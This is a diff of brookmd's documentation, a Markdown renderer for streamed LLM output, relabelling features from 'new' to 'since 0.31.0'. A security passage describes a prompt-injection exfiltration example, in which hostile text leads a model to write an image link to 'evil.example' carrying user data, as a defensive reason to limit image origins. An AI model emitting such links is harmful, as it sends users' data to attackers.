@@ -86,8 +86,7 @@ no colours. See [Styling](#styling).
 ### Plain HTML, no build step
 
 `brookmd/standalone` is one file with the parser inside. Loading it registers
-`<brook-markdown>`. It is new in the release after 0.30.2, so these URLs work once
-that release is on npm:
+`<brook-markdown>` *(since 0.31.0)*:
 
 ```html
 <!doctype html>
@@ -2685,7 +2684,7 @@ stream must be created in client code (a `Response`/`ReadableStream` is not
 serializable across the RSC boundary).
 
 **No build step:** `brookmd/standalone` is one file that registers `<brook-markdown>`.
-It, and everything below marked **new**, needs a release after 0.30.2.
+It, and everything below marked **since 0.31.0**, needs that release or later.
 
 ## Basic usage
 
@@ -2723,7 +2722,7 @@ for you. Check `response.ok` first: any other error body is rendered as the answ
 
 ## Chat UI defaults
 
-The library's defaults are strict CommonMark. `chatDefaults` (**new**) is a frozen
+The library's defaults are strict CommonMark. `chatDefaults` (**since 0.31.0**) is a frozen
 `ParserConfig` for model output: `softBreaks`, `cjkFriendly`, `dirAuto`, `a11y`,
 `blockData`, `gfmMath`, and the raw tags `br`, `sub` and `sup` without attributes. Extend it with a spread at
 module scope. In a Server Component import it from `brookmd/server`.
@@ -2744,17 +2743,17 @@ useEffect(() => { getDefaultPool().warm(); }, []);
 
 | Prop | Type | Default | Meaning |
 |---|---|---|---|
-| `content` or children | `string \| null` | — | **New.** The whole text so far. |
-| `streaming` | `boolean` | open | **New.** `false` finalizes `content`. |
+| `content` or children | `string \| null` | — | **Since 0.31.0.** The whole text so far. |
+| `streaming` | `boolean` | open | **Since 0.31.0.** `false` finalizes `content`. |
 | `stream` | `AsyncIterable<string> \| ReadableStream<Uint8Array> \| Response \| null` | — | One of `client`, `stream`, `content` is required; the first given wins. |
 | `client` | `BrookClient` | — | A client you own. |
 | `config` (alias `streamConfig`) | `ParserConfig` | — | For `content` and `stream`; read once at mount. |
-| `fallback` | `ReactNode` | — | **New.** Shown until the first block, on the server too. |
+| `fallback` | `ReactNode` | — | **Since 0.31.0.** Shown until the first block, on the server too. |
 | `onError` (alias `onStreamError`) | `(err) => void` | `console.error` | Pipe errors; worker fatals carry `err.fatal`. |
 | `components` | `Components` | — | Overrides. **Two prop contracts** — see below. |
 | `sanitize` | `(html: string) => string` | — | Runs before every injection **including the open tail**. |
 | `decorators` | `Decorator[]` | — | Inline TEXT-node matcher. Output is **trusted**. |
-| `urlTransform` | `UrlTransform` | — | Rewrites every URL; output is re-sanitized. `createUrlPolicy()` (**new**) makes one that limits image and link origins. |
+| `urlTransform` | `UrlTransform` | — | Rewrites every URL; output is re-sanitized. `createUrlPolicy()` (**since 0.31.0**) makes one that limits image and link origins. |
 | `onLinkClick` | `(event, { href, text, element }) => void` | — | *Since 0.30.0.* One delegated listener on the root; `preventDefault()` cancels. |
 | `virtualize` | `boolean` | `false` | `content-visibility: auto` on **closed** blocks. |
 | `stickToBottom` | `boolean` | `false` | Emits a snap sentinel; you add `scroll-snap-type: y proximity`. |
@@ -2777,8 +2776,8 @@ useEffect(() => { getDefaultPool().warm(); }, []);
 | `lenientLists` | `false` | | `allowSchemes` | `[]` |
 | `softBreaks` | `false` | | `blockData` | `false` |
 | `a11y` | `false` | | `retainCommittedHtml` | `false` (worker path) |
-| `cjkFriendly` (**new**) | `false` | | `footnoteIdPrefix` (**new**) | none |
-| | | | `htmlAttributes` (**new**) | **`true`** |
+| `cjkFriendly` (**since 0.31.0**) | `false` | | `footnoteIdPrefix` (**since 0.31.0**) | none |
+| | | | `htmlAttributes` (**since 0.31.0**) | **`true`** |
 
 Config is applied once when the stream's parser is created and is **immutable**
 for that stream's lifetime — `reset()` keeps it; use a new client for different
@@ -2876,8 +2875,7 @@ Rust core over JSI, no Web Worker.
 # brookmd — API reference
 
 Everything here is verified against the package source. Entries labelled
-**since 0.30.0** are new in that release.
-**New** marks what needs a release after 0.30.2.
+**since 0.30.0** or **since 0.31.0** are new in that release.
 
 ---
 
@@ -2888,25 +2886,25 @@ is no default export; import from the narrowest subpath you need.
 
 | Subpath | Exports | SSR-safe? |
 |---|---|---|
-| `brookmd` | `BrookClient`, `BrookPool`, `getDefaultPool`, `sourceFingerprint`, `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `chatDefaults`, `createUrlPolicy` (both **new**), `highlight`, `registerLanguage`, `supportedLangs`, `htmlToReact`, `parseTrustedHtml`, `safeUrl`, `wrapLink` + all public types | yes |
+| `brookmd` | `BrookClient`, `BrookPool`, `getDefaultPool`, `sourceFingerprint`, `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `chatDefaults`, `createUrlPolicy` (both **since 0.31.0**), `highlight`, `registerLanguage`, `supportedLangs`, `htmlToReact`, `parseTrustedHtml`, `safeUrl`, `wrapLink` + all public types | yes |
 | `brookmd/client` | `BrookClient`, `BrookPool`, `getDefaultPool`, `sourceFingerprint`, `chatDefaults`, `createUrlPolicy`, `applyPatch`, `emptyBlockStore`; types `BlockStore`, `OutlineEntry`, `PersistableSnapshot` | yes — the constructor never touches `Worker` |
 | `brookmd/react` | `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `chatDefaults`, `createUrlPolicy`, `blockKindProps`, `blocksEqual`; types `BlockErrorInfo`, `UrlPolicyOptions` | yes |
 | `brookmd/server` | `isBrookReady`, `initBrookSync`, `initBrook`, `parseToBlocks`, `renderToString`, `chatDefaults`, `createUrlPolicy` | server-only by design; **React-free** |
 | `brookmd/server/react` | `BrookMarkdownStatic` (hookless, RSC-safe) | server / RSC |
-| `brookmd/stream` (**new**) | `textDeltas`, `smoothStream`, `smoothText`; types `StreamFormat`, `StreamEvent`, `StreamError`, `TextDeltasOptions`, `SmoothOptions`, `SmoothText` | yes |
-| `brookmd/stream/react` (**new**) | `useSmoothText` | yes |
-| `brookmd/enhance` (**new**) | `enhance`, `katexEnhancer`, `mermaidEnhancer`, `tableToolbar`, `tableToRows`, `toCsv`, `toTsv`, `toMarkdownTable`; types `Enhancer`, `EnhanceContext`, … | import-safe; `enhance` needs a DOM |
-| `brookmd/enhance/react` (**new**) | `Enhance` | yes |
-| `brookmd/standalone` (**new**) | one bundled file: registers `<brook-markdown>`; exports `BrookClient`, `BrookPool`, `getDefaultPool`, `mountBrookMarkdown`, `defineBrookMarkdown`, `chatDefaults`, `createUrlPolicy` | browser |
-| `brookmd/in-process` (**new**) | `createInProcessPool`, `createInProcessWorker`: parse on the current thread | yes |
+| `brookmd/stream` (**since 0.31.0**) | `textDeltas`, `smoothStream`, `smoothText`; types `StreamFormat`, `StreamEvent`, `StreamError`, `TextDeltasOptions`, `SmoothOptions`, `SmoothText` | yes |
+| `brookmd/stream/react` (**since 0.31.0**) | `useSmoothText` | yes |
+| `brookmd/enhance` (**since 0.31.0**) | `enhance`, `katexEnhancer`, `mermaidEnhancer`, `tableToolbar`, `tableToRows`, `toCsv`, `toTsv`, `toMarkdownTable`; types `Enhancer`, `EnhanceContext`, … | import-safe; `enhance` needs a DOM |
+| `brookmd/enhance/react` (**since 0.31.0**) | `Enhance` | yes |
+| `brookmd/standalone` (**since 0.31.0**) | one bundled file: registers `<brook-markdown>`; exports `BrookClient`, `BrookPool`, `getDefaultPool`, `mountBrookMarkdown`, `defineBrookMarkdown`, `chatDefaults`, `createUrlPolicy` | browser |
+| `brookmd/in-process` (**since 0.31.0**) | `createInProcessPool`, `createInProcessWorker`: parse on the current thread | yes |
 | `brookmd/dom` | `mountBrookMarkdown`, `tailOpenBlockId`, `createUrlPolicy`, `MOUNT_OPTION_KEYS`, `pickMountOptions`; types `MountHandle`, `MountOptions`, `DomComponents`, `DomBlockComponent` | import-safe; `mountBrookMarkdown` **throws** without `document` |
 | `brookmd/element` | `defineBrookMarkdown`, `parseTriBool`; type `LinkClickHandler` | import-safe; `defineBrookMarkdown` is a no-op without `customElements` |
-| `brookmd/element/jsx` (**new**) | types only: `<brook-markdown>` in React TSX | type-only |
+| `brookmd/element/jsx` (**since 0.31.0**) | types only: `<brook-markdown>` in React TSX | type-only |
 | `brookmd/vue` | `useBrookMarkdown`, `useTailBlockId`, `BrookMarkdown`, `useBrookMarkdownString` | yes |
 | `brookmd/svelte` | `brookMarkdown`, `tailBlockId`, `brookMarkdownString` | yes |
 | `brookmd/solid` | `BrookMarkdown`, `mountSolid`, `setupTailBlockId`, `createTailBlockId`, `setupBrookMarkdownString`, `createBrookMarkdownString` | yes |
 | `brookmd/highlight` | `highlight`, `supportedLangs`, `escapeHtml`, `stepHighlight`, `registerLanguage` (**since 0.30.0**) | yes (pure strings) |
-| `brookmd/languages` (**new**) | 18 `LanguageDef` tables for `registerLanguage`: `dart`, `elixir`, `graphql`, `haskell`, `hcl`, `ini`, `lua`, `makefile`, `nix`, `perl`, `powershell`, `protobuf`, `r`, `scala`, `scss`, `svelte`, `vue`, `zig`; `registerAllLanguages()` registers them all with their usual aliases | yes |
+| `brookmd/languages` (**since 0.31.0**) | 18 `LanguageDef` tables for `registerLanguage`: `dart`, `elixir`, `graphql`, `haskell`, `hcl`, `ini`, `lua`, `makefile`, `nix`, `perl`, `powershell`, `protobuf`, `r`, `scala`, `scss`, `svelte`, `vue`, `zig`; `registerAllLanguages()` registers them all with their usual aliases | yes |
 | `brookmd/html-to-react` | `htmlToReact`, `parseTrustedHtml`, `wrapLink`, `safeUrl`, `decodeEntities` | yes |
 | `brookmd/block-props` | `blockProps`, `extractLang`, `htmlAttrs` | yes |
 | `brookmd/worker-core` | `WorkerCore`; types `ParserLike`, `WorkerCoreDeps` | yes |
@@ -2923,7 +2921,7 @@ from `brookmd/client` for a framework-free core.
 
 `BrookMarkdownProps` is not exported as a type; use the prop names directly.
 One of `client`, `stream` or `content` (or string children) is required; the first one with a value wins, in that order. If they are all `null`, the root is empty.
-Naming none throws. `content`, `streaming`, `config`, `onError` and `fallback` are **new**.
+Naming none throws. `content`, `streaming`, `config`, `onError` and `fallback` are there **since 0.31.0**.
 
 | Prop | Type | Default | Meaning |
 |---|---|---|---|
@@ -3049,14 +3047,14 @@ for different flags.
 | `htmlAllowlist` | `string[]` | unset = off | Engages the safe raw-HTML sanitizer even when `[]` (= allow all but a dangerous set). A non-empty array renders only those tags. |
 | `dropHtmlTags` | `string[]` | unset = off | Tags removed entirely (inner text stays). Also engages the sanitizer. |
 | `blockHtml` | `boolean` | `false` | Extends the sanitizer to CommonMark HTML block types 6–7. Needs `htmlAllowlist`/`dropHtmlTags` to do anything. |
-| `htmlAttributes` | `boolean` | `true` | **New.** `false` renders the sanitizer's tags without attributes. Off in `chatDefaults`: a `class` from the model can cover the page in an app with utility CSS. |
-| `cjkFriendly` | `boolean` | `false` | **New.** `**`, `*` and `~~` work beside Chinese, Japanese and Korean text, and a bare URL ends at `。`. On in `chatDefaults`. |
-| `footnoteIdPrefix` | `string` | none | **New.** Goes into footnote ids (`fn-m1-1`), so that several documents can share a page. `[A-Za-z0-9_-]`, up to 64 characters. |
+| `htmlAttributes` | `boolean` | `true` | **Since 0.31.0.** `false` renders the sanitizer's tags without attributes. Off in `chatDefaults`: a `class` from the model can cover the page in an app with utility CSS. |
+| `cjkFriendly` | `boolean` | `false` | **Since 0.31.0.** `**`, `*` and `~~` work beside Chinese, Japanese and Korean text, and a bare URL ends at `。`. On in `chatDefaults`. |
+| `footnoteIdPrefix` | `string` | none | **Since 0.31.0.** Goes into footnote ids (`fn-m1-1`), so that several documents can share a page. `[A-Za-z0-9_-]`, up to 64 characters. |
 | `allowSchemes` | `string[]` | `[]` | Un-blocklist for overridable-blocked schemes (currently only `file`). Bare names, no colon. |
 | `blockData` | `boolean` | `false` | Populate `block.kind.data` with typed table/heading/code/math/list/container data. |
 | `retainCommittedHtml` | `boolean` | `false` on the worker path | Keep every committed block's HTML inside the parser. The server renderers pin it on. |
 
-`chatDefaults` (**new**) is a frozen `ParserConfig`: `softBreaks`, `cjkFriendly`,
+`chatDefaults` (**since 0.31.0**) is a frozen `ParserConfig`: `softBreaks`, `cjkFriendly`,
 `dirAuto`, `a11y`, `blockData`, `gfmMath`, `htmlAllowlist: ["br", "sub", "sup"]`,
 `blockHtml`, `htmlAttributes: false`. If you add a tag that needs an attribute, set
 `htmlAttributes: true`. React Native ignores `cjkFriendly`, `footnoteIdPrefix` and
@@ -3184,7 +3182,7 @@ block — they never see URLs, code or markup, and a value split by inline marku
 
 ---
 
-## 7. Streams and enhancers (**new**)
+## 7. Streams and enhancers (**since 0.31.0**)
 
 ```ts
 import { textDeltas, smoothStream, smoothText } from "brookmd/stream";
@@ -3250,7 +3248,7 @@ See [../assets/examples/server-render.ts](../assets/examples/server-render.ts).
 # brookmd — framework bindings & bundler setup
 
 One Rust→WASM core, one framework-neutral DOM renderer, thin bindings on top.
-Entries labelled **since 0.30.0** are new in that release. **New** marks what needs a release after 0.30.2.
+Entries labelled **since 0.30.0** or **since 0.31.0** are new in that release.
 
 ---
 
@@ -3351,8 +3349,8 @@ default-on flag.
 |---|---|
 | Content | `markdown`, `src` |
 | Lists | `component-tags`, `allow-schemes` |
-| Parser flags | `gfm-autolinks`, `gfm-alerts`, `gfm-tagfilter`, `gfm-footnotes`, `gfm-math`, `dir-auto`, `lenient-lists`, `soft-breaks`, `a11y`, `unsafe-html`, `block-html`, `retain-committed-html`, `cjk-friendly` (**new**) |
-| Text | `footnote-id-prefix` (**new**) |
+| Parser flags | `gfm-autolinks`, `gfm-alerts`, `gfm-tagfilter`, `gfm-footnotes`, `gfm-math`, `dir-auto`, `lenient-lists`, `soft-breaks`, `a11y`, `unsafe-html`, `block-html`, `retain-committed-html`, `cjk-friendly` (**since 0.31.0**) |
+| Text | `footnote-id-prefix` (**since 0.31.0**) |
 | Renderer flags | `stick-to-bottom`, `virtualize` (both **since 0.30.0**), `highlight-code`, `streaming-highlight` (also `wavefront` / `eager`), `batch`, `morph-open-blocks` |
 
 There is no attribute for `inline-component-tags`, `html-allowlist`,
@@ -3367,7 +3365,7 @@ A self-owned element (`src` / `markdown` / inline text / `append()`) destroys it
 client on disconnect; a caller-supplied `client` is left alone. `src` reads plain markdown,
 not an LLM event stream: for that, `el.client.pipeFrom(response)`.
 
-In React TSX, `import type {} from "brookmd/element/jsx"` (**new**) types the element.
+In React TSX, `import type {} from "brookmd/element/jsx"` (**since 0.31.0**) types the element.
 
 Angular consumes the same element — add `CUSTOM_ELEMENTS_SCHEMA` and call
 `defineBrookMarkdown()` once at bootstrap.
@@ -3478,7 +3476,7 @@ pool is acquired lazily on the first worker-bound operation. Every entrypoint
 cold-imports on a server with `window`/`document`/`navigator`/`Worker` deleted,
 and the controlled-string helpers never feed the parser on the server. `BrookMarkdown`
 does not hydrate `BrookMarkdownStatic`'s markup. To show saved messages in the server's
-HTML, pass the static one as `<BrookMarkdown fallback={…}>` (**new**).
+HTML, pass the static one as `<BrookMarkdown fallback={…}>` (**since 0.31.0**).
 
 Example: [server-render.ts](../assets/examples/server-render.ts).
 
@@ -3535,9 +3533,8 @@ Vite and Node ESM/RSC are.
 
 ### Plain ESM / CDN, no bundler
 
-`brookmd/standalone` (**new**) is one file with the worker and the WASM inside. Loading it
-registers `<brook-markdown>`. These URLs work once a release after 0.30.2 is on npm; pin
-the version in production:
+`brookmd/standalone` (**since 0.31.0**) is one file with the worker and the WASM inside. Loading it
+registers `<brook-markdown>`. Pin the version in production:
 
 ```html
 <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/brookmd/dist/styles.css">
@@ -3582,7 +3579,7 @@ render busts the per-block memo and re-renders the whole document per patch.
 Typechecked files: [../assets/examples/](../assets/examples/tsconfig.json). Whole apps:
 [examples/](https://github.com/siinghd/brookmd/tree/main/examples) in the repository.
 
-**New** marks what needs a release after 0.30.2.
+**Since 0.31.0** marks what needs that release or later.
 
 ---
 
@@ -3643,7 +3640,7 @@ Full file: [ai-sdk-chat.tsx](../assets/examples/ai-sdk-chat.tsx).
 
 ## An LLM event stream without an SDK
 
-**New.** Pass the `Response` and brookmd decodes it, if its type is `text/event-stream`:
+**Since 0.31.0.** Pass the `Response` and brookmd decodes it, if its type is `text/event-stream`:
 
 ```tsx
 const [answer, setAnswer] = useState<Response | null>(null);
@@ -3675,7 +3672,7 @@ textDeltas(response, { format: ({ json }) => (json as { chunk?: string })?.chunk
 
 ## Show text at an even pace
 
-**New.** Tokens arrive in bursts. In React:
+**Since 0.31.0.** Tokens arrive in bursts. In React:
 
 ```tsx
 import { useSmoothText } from "brookmd/stream/react";
@@ -3691,7 +3688,7 @@ Elsewhere, `smoothText((text, done) => client.setContent(text, { done }))` and c
 
 ## Saved messages in the server's HTML
 
-**New.** `fallback` shows until the first block arrives, on the server too:
+**Since 0.31.0.** `fallback` shows until the first block arrives, on the server too:
 
 ```tsx
 <BrookMarkdown
@@ -3713,7 +3710,7 @@ In Next.js render `<BrookMarkdownStatic>` in the Server Component, after
 ## KaTeX
 
 With `gfmMath: true` (on in `chatDefaults`) brookmd marks math up and leaves the drawing to
-KaTeX. `brookmd/enhance` (**new**) typesets each formula once its block has closed, on
+KaTeX. `brookmd/enhance` (**since 0.31.0**) typesets each formula once its block has closed, on
 whatever renderer produced it:
 
 ```tsx
@@ -3754,7 +3751,7 @@ const MathBlock = memo((props: BlockComponentProps) => {
 
 ## Mermaid
 
-**New.** Same wrapper. Mermaid 10 or later is loaded when the first diagram closes:
+**Since 0.31.0.** Same wrapper. Mermaid 10 or later is loaded when the first diagram closes:
 
 ```tsx
 import { mermaidEnhancer } from "brookmd/enhance";
@@ -3858,7 +3855,7 @@ language, or code longer than 50 000 characters, renders as plain escaped text.
 
 ## Copy and download buttons on tables
 
-**New.** `tableToolbar()` adds them to every top-level table, as CSV and Markdown:
+**Since 0.31.0.** `tableToolbar()` adds them to every top-level table, as CSV and Markdown:
 
 ```tsx
 import { tableToolbar } from "brookmd/enhance";
@@ -3940,7 +3937,7 @@ is what you want for screen readers.
 
 ## Limit where images load from
 
-**New.** See [security.md](security.md#1-url-policy) for what it does not cover:
+**Since 0.31.0.** See [security.md](security.md#1-url-policy) for what it does not cover:
 
 ```tsx
 const urlTransform = createUrlPolicy({ images: ["https://cdn.example.com"] });
@@ -4121,7 +4118,7 @@ read hostile text can be made to write `![](https://evil.example/?q=<user data>)
 request goes out without a click. Limit the origins:
 
 ```tsx
-import { createUrlPolicy } from "brookmd/react"; // new after 0.30.2
+import { createUrlPolicy } from "brookmd/react"; // since 0.31.0
 
 const urlTransform = createUrlPolicy({ images: ["https://cdn.example.com"] }); // module scope
 ```
@@ -4350,7 +4347,7 @@ Core-emitted markup you can also target: `code.language-X[data-lang="X"]`,
 `section.footnotes[role="doc-endnotes"]` with `sup.footnote-ref`, and
 `a[data-brook-pending]` for a streaming link whose URL has not arrived yet.
 
-What `brookmd/enhance` draws (new after 0.30.2) has `brook-enhanced`, plus
+What `brookmd/enhance` draws (since 0.31.0) has `brook-enhanced`, plus
 `brook-math-output`, `brook-math-output-display`, `brook-mermaid-output`,
 `brook-mermaid-error` or `brook-table-toolbar`.
 
@@ -4504,7 +4501,7 @@ Symptom → cause → fix.
 
 ## The container is empty: `<div class="brook-md">` with nothing in it and no console output
 
-**Cause.** The parser could not start. After 0.30.2, a worker file that is missing or on
+**Cause.** The parser could not start. Since 0.31.0, a worker file that is missing or on
 another origin is replaced by a copy embedded in the package, and only a failure of both
 leaves the page blank: usually a Content-Security-Policy (see below), or a tab from before a
 deploy whose files are all gone. On 0.30.2 and older, any 404 of the worker does it.
@@ -4672,7 +4669,7 @@ returns the text of one event.
 ## Prices show as math, or math shows as text
 
 **Cause.** `gfmMath` is on (`chatDefaults` turns it on). Prices such as `$5 and $6` are
-recognised, better after 0.30.2, but telling a price from a formula is a guess.
+recognised, better since 0.31.0, but telling a price from a formula is a guess.
 
 **Fix.** Escape a literal dollar as `\$`, or use `\(…\)` for math. Turn it off with
 `{ ...chatDefaults, gfmMath: false }`.
